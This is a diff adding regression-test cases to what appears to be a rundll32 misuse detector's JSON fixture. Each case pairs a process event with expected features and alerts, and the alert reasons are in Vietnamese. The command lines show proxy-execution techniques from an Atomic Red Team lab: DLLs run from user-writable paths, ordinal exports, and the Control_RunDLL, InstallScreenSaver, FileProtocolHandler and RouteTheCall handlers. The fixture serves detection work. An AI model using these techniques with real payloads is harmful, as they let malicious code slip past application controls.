+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe C:\\Users\\Student\\Downloads\\calc.png, StartW",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "C:\\Users\\Student\\Downloads\\calc.png",
+          "target_path_class": "user_writable",
+          "rundll_export_style": "named",
+          "rundll_module_name": "calc.png",
+          "rundll_export_name": "StartW",
+          "rundll_export_arguments": "",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": null,
+          "rundll_handler_target": null,
+          "rundll_handler_target_path_class": "unknown",
+          "rundll_handler_target_extension": null,
+          "rundll_handler_target_parse_status": "not_applicable",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R1",
+            "level": "medium",
+            "match_reason": "module từ đường dẫn user_writable",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe C:\\Users\\Student\\Downloads\\calc.png, StartW",
+              "target_path": "C:\\Users\\Student\\Downloads\\calc.png",
+              "target_path_class": "user_writable",
+              "export_style": "named",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 11,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll\",#2",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll\",#2",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll",
+          "target_path_class": "user_writable",
+          "rundll_export_style": "ordinal",
+          "rundll_module_name": "allthethingsx64.dll",
+          "rundll_export_name": "#2",
+          "rundll_export_arguments": "",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": null,
+          "rundll_handler_target": null,
+          "rundll_handler_target_path_class": "unknown",
+          "rundll_handler_target_extension": null,
+          "rundll_handler_target_parse_status": "not_applicable",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R1",
+            "level": "medium",
+            "match_reason": "module từ đường dẫn user_writable; gọi export bằng ordinal",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll\",#2",
+              "target_path": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll",
+              "target_path_class": "user_writable",
+              "export_style": "ordinal",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 12,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe shell32.dll,Control_RunDLL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll\"",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe shell32.dll,Control_RunDLL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll\"",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "shell32.dll",
+          "target_path_class": "other",
+          "rundll_export_style": "named",
+          "rundll_module_name": "shell32.dll",
+          "rundll_export_name": "Control_RunDLL",
+          "rundll_export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll\"",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": "control_panel",
+          "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll",
+          "rundll_handler_target_path_class": "user_writable",
+          "rundll_handler_target_extension": ".dll",
+          "rundll_handler_target_parse_status": "parsed",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R6",
+            "level": "medium",
+            "match_reason": "rundll32 Control Panel nhận module khác CPL hoặc CPL ở user path/UNC",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe shell32.dll,Control_RunDLL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll\"",
+              "module_path": "shell32.dll",
+              "module_name": "shell32.dll",
+              "export_name": "Control_RunDLL",
+              "export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll\"",
+              "handler_kind": "control_panel",
+              "handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll",
+              "handler_target_path_class": "user_writable",
+              "handler_target_extension": ".dll",
+              "target_parse_status": "parsed",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 13,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe desk.cpl,InstallScreenSaver not_an_scr.scr",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe desk.cpl,InstallScreenSaver not_an_scr.scr",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "desk.cpl",
+          "target_path_class": "other",
+          "rundll_export_style": "named",
+          "rundll_module_name": "desk.cpl",
+          "rundll_export_name": "InstallScreenSaver",
+          "rundll_export_arguments": "not_an_scr.scr",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": "screensaver",
+          "rundll_handler_target": "not_an_scr.scr",
+          "rundll_handler_target_path_class": "other",
+          "rundll_handler_target_extension": ".scr",
+          "rundll_handler_target_parse_status": "parsed",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R7",
+            "level": "medium",
+            "match_reason": "rundll32 gọi InstallScreenSaver với target SCR",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe desk.cpl,InstallScreenSaver not_an_scr.scr",
+              "module_path": "desk.cpl",
+              "module_name": "desk.cpl",
+              "export_name": "InstallScreenSaver",
+              "export_arguments": "not_an_scr.scr",
+              "handler_kind": "screensaver",
+              "handler_target": "not_an_scr.scr",
+              "handler_target_path_class": "other",
+              "handler_target_extension": ".scr",
+              "target_parse_status": "parsed",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 14,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\bin\\_WT.init,krnl",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\bin\\_WT.init,krnl",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\bin\\_WT.init",
+          "target_path_class": "user_writable",
+          "rundll_export_style": "named",
+          "rundll_module_name": "_wt.init",
+          "rundll_export_name": "krnl",
+          "rundll_export_arguments": "",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": null,
+          "rundll_handler_target": null,
+          "rundll_handler_target_path_class": "unknown",
+          "rundll_handler_target_extension": null,
+          "rundll_handler_target_parse_status": "not_applicable",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R1",
+            "level": "medium",
+            "match_reason": "module từ đường dẫn user_writable",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\bin\\_WT.init,krnl",
+              "target_path": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\bin\\_WT.init",
+              "target_path_class": "user_writable",
+              "export_style": "named",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 15,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe url.dll,FileProtocolHandler calc.exe",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe url.dll,FileProtocolHandler calc.exe",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "url.dll",
+          "target_path_class": "other",
+          "rundll_export_style": "named",
+          "rundll_module_name": "url.dll",
+          "rundll_export_name": "FileProtocolHandler",
+          "rundll_export_arguments": "calc.exe",
+          "rundll_proxy_target": null,
+          "rundll_proxy_target_path_class": "unknown",
+          "rundll_proxy_target_parse_status": "not_applicable",
+          "rundll_handler_kind": "file",
+          "rundll_handler_target": "calc.exe",
+          "rundll_handler_target_path_class": "other",
+          "rundll_handler_target_extension": ".exe",
+          "rundll_handler_target_parse_status": "parsed",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R5",
+            "level": "medium",
+            "match_reason": "rundll32 dùng URL handler mở script hoặc executable cục bộ",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe url.dll,FileProtocolHandler calc.exe",
+              "module_path": "url.dll",
+              "module_name": "url.dll",
+              "export_name": "FileProtocolHandler",
+              "export_arguments": "calc.exe",
+              "handler_kind": "file",
+              "handler_target": "calc.exe",
+              "handler_target_path_class": "other",
+              "handler_target_extension": ".exe",
+              "target_parse_status": "parsed",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    },
+    {
+      "test_number": 16,
+      "subcase": 1,
+      "event": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "OriginalFileName": "RUNDLL32.EXE",
+        "CommandLine": "rundll32.exe zipfldr.dll,RouteTheCall \"'%windir%\\System32\\calc.exe'\"",
+        "ProcessGuid": "{REGRESSION}",
+        "ParentProcessGuid": "{PARENT}",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "ParentCommandLine": "cmd.exe"
+      },
+      "expected_before_result": {
+        "EventID": 1,
+        "UtcTime": "2026-11-16 00:00:00.000",
+        "Computer": "OFFLINE-REGRESSION",
+        "ProcessGuid": "{REGRESSION}",
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "rundll32.exe zipfldr.dll,RouteTheCall \"'%windir%\\System32\\calc.exe'\"",
+        "missing_fields": [],
+        "features": {
+          "binary_kind": "rundll32",
+          "has_url": false,
+          "inline_script": false,
+          "target_path": "zipfldr.dll",
+          "target_path_class": "other",
+          "rundll_export_style": "named",
+          "rundll_module_name": "zipfldr.dll",
+          "rundll_export_name": "RouteTheCall",
+          "rundll_export_arguments": "\"'%windir%\\System32\\calc.exe'\"",
+          "rundll_proxy_target": "'%windir%\\System32\\calc.exe'",
+          "rundll_proxy_target_path_class": "other",
+          "rundll_proxy_target_parse_status": "parsed",
+          "rundll_handler_kind": null,
+          "rundll_handler_target": null,
+          "rundll_handler_target_path_class": "unknown",
+          "rundll_handler_target_extension": null,
+          "rundll_handler_target_parse_status": "not_applicable",
+          "parent_name": "cmd.exe",
+          "parent_child_pair": "cmd.exe->rundll32.exe",
+          "no_arguments": false
+        },
+        "alerts": [
+          {
+            "rule_id": "R3",
+            "level": "medium",
+            "match_reason": "rundll32 dùng export proxy để mở chương trình",
+            "evidence": {
+              "Image": "C:\\Windows\\System32\\rundll32.exe",
+              "CommandLine": "rundll32.exe zipfldr.dll,RouteTheCall \"'%windir%\\System32\\calc.exe'\"",
+              "module_name": "zipfldr.dll",
+              "module_path": "zipfldr.dll",
+              "export_name": "RouteTheCall",
+              "export_arguments": "\"'%windir%\\System32\\calc.exe'\"",
+              "proxy_target": "'%windir%\\System32\\calc.exe'",
+              "proxy_target_path_class": "other",
+              "target_parse_status": "parsed",
+              "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+            }
+          }
+        ],
+        "status": "alert"
+      }
+    }
+  ]
+}
